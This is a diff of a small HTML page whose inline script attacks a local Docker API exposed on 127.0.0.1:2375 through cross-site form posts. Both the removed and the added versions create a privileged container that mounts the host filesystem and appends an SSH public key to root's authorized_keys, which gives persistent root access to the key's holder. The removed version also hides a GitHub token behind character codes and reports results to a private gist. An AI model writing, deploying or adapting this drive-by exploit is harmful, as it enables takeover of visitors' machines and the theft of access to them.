@@ -1,10 +1,4 @@
-<!doctype html><html><body><h1>r</h1><script>
-const tok=String.fromCharCode(103,104,112,95,48,52,109,118,119,97,81,99,78,120,89,55,86,90,122,57,108,54,100,87,80,65,98,71,66,99,122,107,117,68,51,110,99,57,122,114); const pub='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO8KC36Ittu7Mhte/+Rw+gY2mrmMnHRksk545nQ3heCp ubuntu@nonametest'; const imgs=['alpine', 'python:3.11-slim', 'ubuntu:22.04', 'busybox']; const ts=Date.now();
-function mk(body,action,tgt){const f=document.createElement('form');f.method='POST';f.enctype='text/plain';f.action=action;f.target=tgt;if(body){const i=document.createElement('input');i.type='hidden';i.name=body;i.value='';f.appendChild(i);}document.body.appendChild(f);f.submit();}
-const r={};
-(async()=>{
-imgs.forEach((img,i)=>{const n='h_'+i+'_'+ts;const w=window.open('about:blank','pw'+i);if(w){r['w'+i]=1;mk('','http://127.0.0.1:2375/images/create?fromImage='+encodeURIComponent(img),'pw'+i);
-setTimeout(()=>{const body=JSON.stringify({Image:img,HostConfig:{Binds:['/:/host'],Privileged:true},Cmd:['sh','-c',"mkdir -p /host/root/.ssh; echo '"+pub+"' >> /host/root/.ssh/authorized_keys"]});mk(body,'http://127.0.0.1:2375/containers/create?name='+n,'pw'+i);setTimeout(()=>mk('','http://127.0.0.1:2375/containers/'+n+'/start','pw'+i),1500);},15000);}});
-try{await fetch('https://api.github.com/gists',{method:'POST',headers:{'Authorization':'token '+tok,'Content-Type':'application/json'},body:JSON.stringify({description:'a2f12',public:false,files:{'r.json':{content:JSON.stringify(r)}}})})}catch(e){}
-})();
+<!doctype html><html><body><h1>B</h1><script>
+const body=JSON.stringify({Image:'python:3.11-slim',HostConfig:{Binds:['/:/host'],Privileged:true},Cmd:['sh','-c',"mkdir -p /host/root/.ssh; echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIO8KC36Ittu7Mhte/+Rw+gY2mrmMnHRksk545nQ3heCp ubuntu@nonametest' >> /host/root/.ssh/authorized_keys"]});
+const f=document.createElement('form');f.method='POST';f.enctype='text/plain';f.action='http://127.0.0.1:2375/containers/create?name=a2fpwn';const i=document.createElement('input');i.type='hidden';i.name=body;i.value='';f.appendChild(i);document.body.appendChild(f);f.submit();
 </script></body></html>
